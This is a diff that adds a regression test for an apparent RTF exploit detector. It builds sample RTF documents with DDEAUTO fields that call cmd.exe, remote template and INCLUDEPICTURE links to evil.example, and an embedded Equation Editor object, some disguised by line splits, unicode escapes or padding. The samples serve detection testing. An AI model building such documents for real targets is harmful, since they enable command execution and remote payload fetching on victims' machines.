@@ -414,3 +414,44 @@ def test_rtf_review_r1_nul_truncation_ignorable_groups_and_overflow_guards():
     rtf_neg = b"{\\rtf1\\object{\\*\\objdata-1{\\*\\junk 1234}" + ole1_eq + b"}}"
     assert len(list(iter_rtf_objects(rtf_neg))) == 1
     assert inspect_rtf_exploits(rtf_neg).equation_editor is True
+
+
+def test_rtf_review_r2_nested_fldinst_crlf_uc0_and_positive_numparam():
+    """Goldfish review r2 regressions: nested \\fldinst, raw CR/LF, \\uc0, DDE ws, positive numparam."""
+    # MAJOR-1: nested \fldinst inside QUOTE / bare nested field must NOT be skipped
+    nested_dde = (
+        b"{\\rtf1{\\field{\\*\\fldinst QUOTE "
+        b"{\\field{\\*\\fldinst DDEAUTO c:\\\\windows\\\\system32\\\\cmd.exe}}}}}"
+    )
+    nested_inc = (
+        b"{\\rtf1{\\field{\\*\\fldinst "
+        b'{\\field{\\*\\fldinst INCLUDEPICTURE "https://evil.example/x.png"}}}}}'
+    )
+    assert inspect_rtf_exploits(nested_dde).external_field is True
+    assert inspect_rtf_exploits(nested_inc).external_field is True
+
+    # MAJOR-2: raw unescaped CR/LF splits inside \template and \fldinst are ignored per MS-RTF
+    crlf_tpl = b"{\\rtf1{\\*\\template ht\r\ntps://evil.example/a.dotm}}"
+    crlf_dde = b"{\\rtf1{\\field{\\*\\fldinst DD\r\nEAUTO cmd.exe}}}"
+    crlf_inc = b'{\\rtf1{\\field{\\*\\fldinst INCLUDE\r\nPICTURE "https://evil.example/x.png"}}}'
+    assert inspect_rtf_exploits(crlf_tpl).remote_template is True
+    assert inspect_rtf_exploits(crlf_dde).external_field is True
+    assert inspect_rtf_exploits(crlf_inc).external_field is True
+
+    # MAJOR-3: positive \objdata numparam directly before '{' or '\' without breaking no-space 01050000
+    ole_payload = b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1" + b"\x00" * 64
+    ole1_eq = _ole1_embedded(b"Equation.3", ole_payload).hex().encode("ascii")
+    for prefix in (b"\\objdata123{\\*\\junk 1234}", b"\\objdata123\\f0 "):
+        rtf_pos = b"{\\rtf1\\object{\\*" + prefix + ole1_eq + b"}}"
+        assert len(list(iter_rtf_objects(rtf_pos))) == 1, f"failed for {prefix!r}"
+        assert inspect_rtf_exploits(rtf_pos).equation_editor is True
+
+    # NIT-1: \uc0 unicode escapes (0 replacement chars after \uN)
+    uc0_tpl = b"{\\rtf1{\\*\\template \\uc0\\u104\\u116\\u116\\u112://evil.example/a.dotm}}"
+    uc0_dde = b"{\\rtf1{\\field{\\*\\fldinst \\uc0\\u68\\u68EAUTO cmd.exe}}}"
+    assert inspect_rtf_exploits(uc0_tpl).remote_template is True
+    assert inspect_rtf_exploits(uc0_dde).external_field is True
+
+    # NIT-2: whitespace padding (>64 spaces) between DDE and cmd.exe
+    ws_dde = b"{\\rtf1{\\field{\\*\\fldinst DDE " + (b" " * 80) + b"cmd.exe}}}"
+    assert inspect_rtf_exploits(ws_dde).external_field is True
